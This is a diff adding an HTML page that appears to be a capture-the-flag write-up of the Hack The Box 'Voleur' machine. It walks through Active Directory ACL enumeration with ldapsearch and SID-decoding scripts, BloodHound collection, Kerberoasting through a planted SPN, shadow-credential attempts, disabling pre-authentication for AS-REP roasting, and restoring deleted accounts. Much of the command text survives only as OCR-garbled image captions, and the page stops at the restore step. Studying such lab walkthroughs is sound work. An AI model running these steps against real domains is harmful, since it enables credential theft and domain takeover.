@@ -1,0 +1,492 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Voleur - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Voleur, a Hack The Box machine: ACL abuse across Active Directory, BloodHound paths, DPAPI secrets and an NTDS dump all the way to Domain Admin.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Voleur</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-10-08">October 8, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>38 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty hard">Hard</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">Kerberos</span>
+                <span class="writeup-tag">ACL Abuse</span>
+                <span class="writeup-tag">BloodHound</span>
+                <span class="writeup-tag">Shadow Credentials</span>
+                <span class="writeup-tag">DPAPI</span>
+                <span class="writeup-tag">NTDS</span>
+              </div>
+            </div>
+
+            
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          
+          
+          <p>As is common in real-life Windows pentests, you start the Voleur box with credentials for the following account: <code>ryan.naylor</code> / <code>HollowOct31Nyt</code>.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/01.png" alt="» nmap -p53,88,135,139,389,445,464,593,636,2222,3268,3269, 5985, 9389, 49664, 49668 , 5644" width="1469" height="854" loading="lazy" decoding="async"></figure>
+          <p>We need the public key.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/02.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1414" height="385" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/03.png" alt="SMB 10.10.11.76 445 10.10.11.76 *1 x64 (name:10.10.11.76) (domain:10.10.11.76) (signing:" width="1391" height="163" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/04.png" alt=" smbmap -H 10.10.11.76 -u ryan.naylor -p HollowOct3iNyt" width="675" height="129" loading="lazy" decoding="async"></figure>
+          <p>Isn't that the password anymore?</p>
+          <p>OK, we don't know if the password is real, so let's authenticate against LDAP and check.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/05.png" alt=" ldapsearch -x -H ldap://10.10.11.76 -D ryan.naylor@voleur.htb -w HollowOct31Nyt -b " width="1481" height="71" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/06.png" alt="base dc=voleur,dc=htb with scope subtree" width="1009" height="908" loading="lazy" decoding="async"></figure>
+          <p>They are valid.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/07.png" alt=") cat ldap dump  grep -i objectClass: user -A 10 -B 10" width="793" height="625" loading="lazy" decoding="async"></figure>
+          <p>We can enumerate users.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/08.png" alt="dn: CN=Marie Bryant,OU=First-Line Support Technicians,DC=voleur,DC=htb" width="869" height="449" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/09.png" alt="dn: CN=Lacey Miller,0U=Second-Line Support Technicians,DC=voleur,DC=htb" width="866" height="453" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/10.png" alt=" cat ldap dump  grep -i userPrincipalName" width="614" height="242" loading="lazy" decoding="async"></figure>
+          <p>Let's build a user list and try Kerberoasting or AS-REP Roasting.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/11.png" alt="» cat ldap dump  grep -i userPrincipalName  awk -F ' ' '{print $2}'  tr -d ' '  user" width="1023" height="323" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/12.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1919" height="226" loading="lazy" decoding="async"></figure>
+          <p>But we saw LDAP does authenticate us.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/13.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.p)" width="814" height="478" loading="lazy" decoding="async"></figure>
+          <p>No one is AS-REP roastable.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/14.png" alt=" ldapsearch -x -H ldap://10.10.11.76 -D ryan.naylor@voleur.htb -w 'HollowOct31Nyt' -b " width="1443" height="160" loading="lazy" decoding="async"></figure>
+          <p>This way we can see which users are Kerberoastable using LDAP.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/15.png" alt="dn: CN=krbtgt,CN=Users,DC=voleur ,DC=htb" width="949" height="552" loading="lazy" decoding="async"></figure>
+          <p>Only krbtgt.</p>
+          <p>Since ldapdomaindump is not working, let's enumerate every user we found with ldapsearch.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/16.png" alt=" ldapsearch -x -H ldap://10.10.11.76 -D ryan.naylor@voleur.htb -w 'HollowOct31Nyt' -b " width="1704" height="231" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/17.png" alt="dn: CN=Marie Bryant,OU=First-Line Support Technicians,DC=voleur,DC=htb" width="882" height="883" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/18.png" alt="dn: CN=Lacey Miller,0U=Second-Line Support Technicians,DC=voleur,DC=htb" width="878" height="909" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/19.png" alt="dn: CN=svc_ldap,0U=Service Accounts,DC=voleur,DC=htb" width="782" height="871" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/20.png" alt="dn: CN=svc_backup,0U=Service Accounts,DC=voleur,DC=htb" width="789" height="814" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/21.png" alt="dn: CN=svc_iis,0U=Service Accounts,DC=voleur,DC=htb" width="765" height="818" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/22.png" alt="dn: CN=Jeremy Combs,0U=Third-Line Support Technicians,DC=voleur,DC=htb" width="853" height="918" loading="lazy" decoding="async"></figure>
+          <p>This is the user that can use WinRM.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/23.png" alt="dn: CN=svc_winrm,0U=Service Accounts,DC=voleur,DC=htb" width="805" height="862" loading="lazy" decoding="async"></figure>
+          <p>OK, with LDAP we can also manually enumerate users' ACEs and privileges through a value called nTSecurityDescriptor.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/24.png" alt="&lt;redacted&gt; j G+pmYbZPJ" width="1881" height="683" loading="lazy" decoding="async"></figure>
+          <p>Now we have to decode it.</p>
+          <p>In PowerShell.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/25.png" alt="QFKbAQEAAAAAAAUKAAAABQAUABAAAAABAAAAAE TWTMAGOBGNaACqAGUFKQEFAAAAAAAFFQAAAPN jG+pmYbZPJ5zN" width="1223" height="528" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/26.png" alt="0:5-1-5-21-3927696377-1337352550-2781715495-512G: S-1-5-21-3927696377-1337352550-278171549" width="1902" height="750" loading="lazy" decoding="async"></figure>
+          <p>Now we have to parse it.</p>
+          <p>We use that script.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/27.png" alt="SID:S-1-5-21-3927696377-1337352550-2781715495-553 Account:SID no traducido:" width="1916" height="853" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/28.png" alt="SID:S-" width="1919" height="652" loading="lazy" decoding="async"></figure>
+          <p>So those SIDs are the ones with permission over the user we dumped.</p>
+          <p>Which means we need to know which SID belongs to which user.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/29.png" alt=" ldapsearch -LLL -x -H ldap://10.10.11.76 -D ryan.naylor@voleur.htb -w 'HollowOct3iNyt'" width="1806" height="124" loading="lazy" decoding="async"></figure>
+          <p>The annoying part: the SIDs are in Windows base64, but we can try to decode them.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/30.png" alt="objectSid: : &lt;redacted&gt;" width="902" height="930" loading="lazy" decoding="async"></figure>
+          <p>We have the following script.</p>
+          <pre data-language="python"><code>#!/usr/bin/env python3
+import base64, re, sys
+
+def decode_sid(b):
+    # b: bytes
+    rev = b[0]
+    subcount = b[1]
+    id_auth = int.from_bytes(b[2:8], byteorder='big')
+    sid = f"S-{rev}-{id_auth}"
+    offset = 8
+    for i in range(subcount):
+        sub = int.from_bytes(b[offset:offset+4], byteorder='little')
+        sid += f"-{sub}"
+        offset += 4
+    return sid
+
+ldif = open('users_sid.ldif','rb').read().decode('utf-8',errors='ignore')
+entries = re.split(r'\n(?=dn: )', ldif)  # separa por entradas si hay dn
+
+for e in entries:
+    name = None
+    sid_b64 = None
+    m = re.search(r'sAMAccountName:\s*(\S+)', e, flags=re.IGNORECASE)
+    if m:
+        name = m.group(1)
+    m2 = re.search(r'objectSid::\s*([A-Za-z0-9+/=]+)', e)
+    if m2:
+        sid_b64 = m2.group(1)
+    if sid_b64:
+        try:
+            b = base64.b64decode(sid_b64)
+            sid = decode_sid(b)
+        except Exception as ex:
+            sid = f"ERROR:{ex}"
+    else:
+        sid = None
+    if name or sid:
+        print(f"{name or '-'}\t{sid or '-'}")</code></pre>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/31.png" alt="Administrator S-1-5-21-3927696377-1337352550-2781715495-500" width="737" height="356" loading="lazy" decoding="async"></figure>
+          <p>Let's pull the SIDs of the groups too.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/32.png" alt=" ldapsearch -LLL -x -H ldap://10.10.11.76 -D “ryan.naylor@voleur.htb -w 'HollowOct3iNyt'" width="1893" height="68" loading="lazy" decoding="async"></figure>
+          <p>For groups we have the following script.</p>
+          <pre data-language="python"><code>#!/usr/bin/env python3
+# ldif_groups2sid.py
+import base64, re, sys
+
+def decode_sid(b):
+    # b: bytes
+    if len(b) &lt; 8:
+        return "INVALID"
+    rev = b[0]
+    subcount = b[1]
+    id_auth = int.from_bytes(b[2:8], byteorder='big')
+    sid = f"S-{rev}-{id_auth}"
+    offset = 8
+    for i in range(subcount):
+        if offset+4 &gt; len(b):
+            break
+        sub = int.from_bytes(b[offset:offset+4], byteorder='little')
+        sid += f"-{sub}"
+        offset += 4
+    return sid
+
+# Read LDIF
+data = open('groups_sid.ldif', 'rb').read().decode('utf-8', errors='ignore')
+entries = re.split(r'\n(?=dn: )', data) if 'dn:' in data else data.split('\n\n')
+
+out = []
+for e in entries:
+    name = None
+    sam = None
+    sid_b64 = None
+    m = re.search(r'cn:\s*(.+)', e)
+    if m:
+        name = m.group(1).strip()
+    m2 = re.search(r'sAMAccountName:\s*(\S+)', e)
+    if m2:
+        sam = m2.group(1).strip()
+    m3 = re.search(r'objectSid::\s*([A-Za-z0-9+/=]+)', e)
+    if m3:
+        sid_b64 = m3.group(1).strip()
+    sid = None
+    if sid_b64:
+        try:
+            b = base64.b64decode(sid_b64)
+            sid = decode_sid(b)
+        except Exception as ex:
+            sid = f"ERR:{ex}"
+    if name or sam or sid:
+        out.append((name or "-", sam or "-", sid or "-"))
+
+# Print table
+print("{:50} {:30} {}".format("cn", "sAMAccountName", "SID"))
+print("-"*100)
+for cn, sam, sid in out:
+    print("{:50} {:30} {}".format(cn[:50], sam[:30], sid))</code></pre>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/33.png" alt="Administrators Administrators 5-1-5-32-544" width="1365" height="915" loading="lazy" decoding="async"></figure>
+          <p>Since we are ryan.naylor, and we belong to the group...</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/34.png" alt="memberOf: CN=First-Line Technicians,DC=voleur,DC=htb" width="613" height="123" loading="lazy" decoding="async"></figure>
+          <p>...we want to know whether that group's SID (or our user's) shows up in someone else's nTSecurityDescriptor.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/35.png" alt="First-Line Technicians First-Line 5-1-5-21-3927696377-1337352550-2781715495-1112" width="1337" height="187" loading="lazy" decoding="async"></figure>
+          <p>Those are the SIDs we care about.</p>
+          <p>Let's start with marie.bryant's.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/36.png" alt="&lt;redacted&gt; j G+pmYbZPJ" width="1913" height="568" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/37.png" alt="BRoLAAgAAAADAAAAPMOCmZWNAEaL /LGZ1lxZcuoZ6Llr/mDdARooUAqgAnSe1BAQAAAAAABQ0AAAAFGIgAEAAAAAN" width="1332" height="295" loading="lazy" decoding="async"></figure>
+          <p>Nothing.</p>
+          <p>I'll keep doing the same until something interesting shows up.</p>
+          <p>OK, we found something.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/38.png" alt="SID:S-1-5-21-3927696377-1337352550-2781715495-1106 Account:SID no traducido: S-1-5-21-392" width="1898" height="72" loading="lazy" decoding="async"></figure>
+          <p>That SID belongs to svc_ldap.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/39.png" alt=") cat sids  grep S-1-5-21-3927696377-1337352550-2781715495-1106" width="741" height="90" loading="lazy" decoding="async"></figure>
+          <p>And that nTSecurityDescriptor belongs to svc_winrm.</p>
+          <p>Meaning svc_ldap has WriteProperty over svc_winrm.</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/40.png" alt="SID:5-1-5-21-3927696377-1337352550-2781715495-1602 Account:SID no traducido: 5-1-5-21-392" width="1907" height="54" loading="lazy" decoding="async"></figure>
+          <p>Our eyes light up.</p>
+          <p>That is the Restore_users SID and that is lacey.williams' nTSecurityDescriptor: members of that group have WriteProperty over this user.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/41.png" alt="member: CN=svc_ldap,0U=Service Accounts,DC=voleur,DC=htb" width="710" height="149" loading="lazy" decoding="async"></figure>
+          <p>And svc_ldap is a member of that group.</p>
+          <p>OK, let's look at this group's nTSecurityDescriptor.</p>
+          <p>It has nothing.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/42.png" alt="-b CN=Restore_Users,DC=voleur,DC=htb nTSecurityDescriptor" width="917" height="289" loading="lazy" decoding="async"></figure>
+          <p>Commands to parse the nTSecurityDescriptor:</p>
+          <pre data-language="powershell"><code># en Windows PowerShell
+$base64 = "BASE64DATA_AQUI"
+$bytes = [System.Convert]::FromBase64String($base64)
+# RawSecurityDescriptor constructor: (byte[], offset)
+$sd = New-Object System.Security.AccessControl.RawSecurityDescriptor($bytes, 0)
+$dacl = $sd.DiscretionaryAcl
+foreach ($ace in $dacl) {
+    $sid = $ace.SecurityIdentifier.Value
+    $acct = $null
+    try { $acct = $ace.SecurityIdentifier.Translate([System.Security.Principal.NTAccount]).Value } catch { $acct = "&lt;SID no traducido: $sid&gt;" }
+    $mask = [uint32]$ace.AccessMask
+    $rights = [System.Enum]::ToObject([System.DirectoryServices.ActiveDirectoryRights], $mask)
+    Write-Host ("SID:{0} Account:{1} Mask:0x{2:X8} Rights:{3}" -f $sid, $acct, $mask, $rights)
+}</code></pre>
+          <p>Command to get a group's nTSecurityDescriptor:</p>
+          <pre data-language="bash"><code>ldapsearch -LLL -o ldif-wrap=no \
+  -E '!1.2.840.113556.1.4.801=::MAMCAQc=' \
+  -x -H ldap://10.10.11.76 \
+  -D "ryan.naylor@voleur.htb" -w 'HollowOct31Nyt' \
+  -b "CN=Second-Line Technicians,DC=voleur,DC=htb" nTSecurityDescriptor</code></pre>
+          <p>Command to get a user's nTSecurityDescriptor:</p>
+          <pre data-language="bash"><code>ldapsearch -LLL -o ldif-wrap=no \
+  -E '!1.2.840.113556.1.4.801=::MAMCAQc=' \
+  -x -H ldap://10.10.11.76 \
+  -D 'ryan.naylor@voleur.htb' -w 'HollowOct31Nyt' \
+  -b "dc=voleur,dc=htb" \
+  "(&amp;(objectClass=user)(sAMAccountName=marie.bryant))" nTSecurityDescriptor</code></pre>
+          <p>OK, we saw that NTLM auth doesn't work here the way it usually does for SMB and services.</p>
+          <p>But since Kerberos is enabled, let's see if we can authenticate with a Kerberos ticket.</p>
+          <p>Let's add the REALM to /etc/krb5.conf.</p>
+          <p>We add this:</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/43.png" alt="-utoronto.ca = UTORONTO.CA" width="623" height="327" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/44.png" alt="@) Ewlordvortex/Academia/maquinas/maquina/nmap » &amp; » took B 12s  v  kinit ryan.naylor@VOL" width="1209" height="185" loading="lazy" decoding="async"></figure>
+          <p>We request the ticket.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/45.png" alt="10/10/2025 ©5:27:22 10/10/2025 15:27:22 krbtgt/VOLEUR.HTB@VOLEUR.HTB" width="835" height="275" loading="lazy" decoding="async"></figure>
+          <p>There it is.</p>
+          <p>Let's see if we can enumerate anything over SMB.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/46.png" alt="SMB 10.10.11.76 445 10.10.11.76 *1 x64 (name:10.10.11.76) (domain:10.10.11.76) (signing:T" width="1395" height="137" loading="lazy" decoding="async"></figure>
+          <p>Yes, we can connect.</p>
+          <p>So we export the kcache Kerberos gave us.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/47.png" alt=") export KRBSCCMAME=./tmp/ (3 rb5cc75 -" width="387" height="75" loading="lazy" decoding="async"></figure>
+          <p>And we can use BloodHound's ingestor with LDAP in nxc.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/48.png" alt=" nxc ldap 10.10.11.76 --bloodhound --collection ALL --dns-server 10.10.11.76 --use-kcache" width="1794" height="293" loading="lazy" decoding="async"></figure>
+          <p>Let's open it in BloodHound.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/49.png" alt="Sonars SVC_WINRM@VOLEUR HTB" width="675" height="238" loading="lazy" decoding="async"></figure>
+          <p>One way or another we have to become svc_ldap.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/50.png" alt="NE SUPPORT TECHNICIANS@VOLEUR HTB JEREMY.COMBS@VOLEURHTB" width="856" height="418" loading="lazy" decoding="async"></figure>
+          <p>Becoming Jeremy is also a good idea.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/51.png" alt="SMB DC.voleur.htb 445  DC * x64 (name:DC) (domain:voleur.htb) (signing:True) (SMBvi:Fals" width="1285" height="381" loading="lazy" decoding="async"></figure>
+          <p>And yes, there are shares.</p>
+          <p>Note: we use --dns-server and DC.voleur.htb because that is what SMB asks for.</p>
+          <p>Let's read the IT one.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/52.png" alt="SPIDER_PLUS DC.voleur.htb 445 DC * Started module spidering_plus with the following opti" width="1511" height="726" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/53.png" alt="First-Line Support/Access_Review.xlsx:" width="655" height="262" loading="lazy" decoding="async"></figure>
+          <p>It found that file.</p>
+          <p>Let's look at it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/54.png" alt=";oleur htb/Policies/{31B2F340-016D- 1102 945F-00C04FBI84F9}/MACHINE/Microsoft/wW S MT/Aus" width="1198" height="94" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/55.png" alt=" nxc smb DC.voleur.htb --use-kcache --dns-server 10.10.11.76 --get-file 'First-Line Suppo" width="1504" height="180" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/56.png" alt="@) =/tmp/nxc_hosted/nxc_spider_plus  &amp; D v" width="684" height="234" loading="lazy" decoding="async"></figure>
+          <p>We can try opening it with LibreOffice.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/57.png" alt="fle:/lftmpinxc_hostedinxc_spider_plus/acces_reviewxisx" width="633" height="217" loading="lazy" decoding="async"></figure>
+          <p>It is encrypted.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/58.png" alt="Loaded 1 password hash (0ffice, 2007/2010/2013 SHA1 256/256 AVX2 8x / SHA512 256/256 AVX2" width="1119" height="351" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/59.png" alt="Marie Bryant" width="1555" height="422" loading="lazy" decoding="async"></figure>
+          <p>Do we have credentials?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/60.png" alt="Valid starting Expires Service principal" width="836" height="247" loading="lazy" decoding="async"></figure>
+          <p>Yes, it is the LDAP credential.</p>
+          <p>So as svc_ldap we have WriteSPN over svc_winrm.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/61.png" alt="ENTERPRISE ADMINS@VOL" width="903" height="376" loading="lazy" decoding="async"></figure>
+          <p>Also as svc_ldap we have GenericWrite over Lacey Miller.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/62.png" alt="against a specific one i specified in the command line, and then obtain a crackable hash." width="731" height="444" loading="lazy" decoding="async"></figure>
+          <p>We can assign a fake SPN to svc_winrm and Kerberoast it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/63.png" alt="$krb5tgs$23$+lacey.miller$VOLEUR.HTB$voleur.htb/lacey.miller*x$b0959486T48c2c0cf48ab02027a" width="1884" height="742" loading="lazy" decoding="async"></figure>
+          <p>We have lacey.miller's hash and svc_winrm's.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/64.png" alt="* Device #1: pthread-haswell-AMD Ryzen 5 7520U with Radeon Graphics, 2843/5750 MB (102:" width="894" height="350" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/65.png" alt="&lt;redacted&gt; 1lac41eaadbe" width="1919" height="322" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/66.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_det:" width="842" height="319" loading="lazy" decoding="async"></figure>
+          <p>We are in, gentlemen.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/67.png" alt="Service Accounts" width="1456" height="316" loading="lazy" decoding="async"></figure>
+          <p>Something tells us we should escalate to Jeremy.</p>
+          <p>Let's escalate to Lacey.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/68.png" alt="Install the latest PowerShell for new features and improvements! https://aka.ms/PSWindows" width="1340" height="648" loading="lazy" decoding="async"></figure>
+          <p>We send ourselves a reverse shell as ryan to see what we can enumerate as this user.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/69.png" alt="Mode LastWriteTime Length Name" width="858" height="653" loading="lazy" decoding="async"></figure>
+          <p>If there are more folders like that, we assume a user in those groups can access them.</p>
+          <p>For example, lacey.miller is part of the Second-Line Support group.</p>
+          <p>So we must escalate to her.</p>
+          <p>Remember svc_winrm has GenericWrite over this user.</p>
+          <p>Kerberoasting got us nowhere, so let's try Shadow Credentials.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/70.png" alt=") certipy -debug shadow auto -dc-ip 10.10.11.76 -k -account lacey.miller -target DC.voleur" width="1516" height="318" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/71.png" alt="- Got error while trying to request TGT: Kerberos SessionError: KDC_ERR_PADATA_TYPE_NOSU" width="1406" height="360" loading="lazy" decoding="async"></figure>
+          <p>Certificate authentication is not allowed.</p>
+          <p>Let's do it from Windows.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/72.png" alt="» cp /home/lordvortex/Exploits/Whisker.exe /home/lordvortex/Exploits/Rubeus.exe ." width="1079" height="118" loading="lazy" decoding="async"></figure>
+          <p>We have to upload those two.</p>
+          <p>But remember we need a reverse shell as svc_ldap.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/73.png" alt="* No pass was provided. The certificate will be stored with the password 8HRcwPYKMrowScd" width="1896" height="795" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/74.png" alt="0Jw6DWE+QXLKZ/9IvHBK j &lt;redacted&gt; iamYHXy6FVRNsSar C+6GMi3N" width="1740" height="465" loading="lazy" decoding="async"></figure>
+          <p>And no, it does not support certificate authentication.</p>
+          <p>We need another way to abuse GenericWrite.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/75.png" alt="Second-Line Support Technician" width="760" height="60" loading="lazy" decoding="async"></figure>
+          <p>Could we restore that deleted account?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/76.png" alt="kinit: Client 'todd.wolfe@OLEUR.HTB' not found in Kerberos database while getting initial " width="1182" height="150" loading="lazy" decoding="async"></figure>
+          <p>It seems it is deleted.</p>
+          <p>But</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/77.png" alt="*Evil-WinRM* PS C:\Users\svc_winrm\Documents Get-ADObject -filter 'isDeleted -eq $true' -" width="1384" height="108" loading="lazy" decoding="async"></figure>
+          <p>it tells us nothing.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/78.png" alt="PS C:\Windows\system32 Get-ADUser lacey.miller  Set-ADAccountControl -doesnotrequireprea" width="1098" height="144" loading="lazy" decoding="async"></figure>
+          <p>Let's make lacey.miller AS-REP roastable.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/79.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1011" height="448" loading="lazy" decoding="async"></figure>
+          <p>Sure enough, the one saying the password expired is lacey.miller's.</p>
+          <p>Let's check what we can do with the other users whose password we have.</p>
+          <p>We connect as svc_iis since we have its password.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/80.png" alt="Directory: C:\inetpub" width="927" height="368" loading="lazy" decoding="async"></figure>
+          <p>This is normal Windows stuff, I doubt the way in is here.</p>
+          <p>We saw something curious in Users.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/81.png" alt="- RunasCsException: The username todd.wolfe has not been found. LookupAccountName failed" width="1757" height="519" loading="lazy" decoding="async"></figure>
+          <p>Wasn't that user deleted?</p>
+          <p>Let's look at this.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/82.png" alt="ObjectDN : OU=Second-Line Support Technicians,DC=voleur,DC=htb" width="885" height="294" loading="lazy" decoding="async"></figure>
+          <p>svc_ldap is part of Restore_Users, which has WriteProperty over the Second-Line Support group.</p>
+          <p>We could try adding a user to that group.</p>
+          <p>But more than that: it means we can add users to that OU - so, given todd.wolfe was part of that OU, can we re-enable his account?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/83.png" alt="PS C:\Tools\tools Enable-ADAccount -Identity todd.wolfee" width="622" height="53" loading="lazy" decoding="async"></figure>
+          <p>Looks like yes.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/84.png" alt="PS C:\Tools\tools Get-ADUser -Identity todd.wolfe -Properties Enabled  Select-Object N" width="1115" height="312" loading="lazy" decoding="async"></figure>
+          <p>And indeed.</p>
+          <p>Let's try connecting as Todd.</p>
+          <p>We don't know why, but right after enabling it, it said no - it suddenly vanished.</p>
+          <p>But it also has this extended right.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/85.png" alt="ActiveDirectoryRights" width="848" height="307" loading="lazy" decoding="async"></figure>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/86.png" alt="B8 Cursos WM Bugbounty N EPT  OSINT W Vulnerabilites  Privilege escalation MM A 7 47pb-b" width="1145" height="895" loading="lazy" decoding="async"></figure>
+          <p>Can we resurrect users?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/voleur/87.png" alt="PS C:\Users Get-ADObject -Filter 'isDeleted -eq $true' -IncludeDeletedObjects" width="1201" height="450" loading="lazy" decoding="async"></figure>
+          <p>And there is a tombstone.</p>
+          <p>Let's restore it.</p>
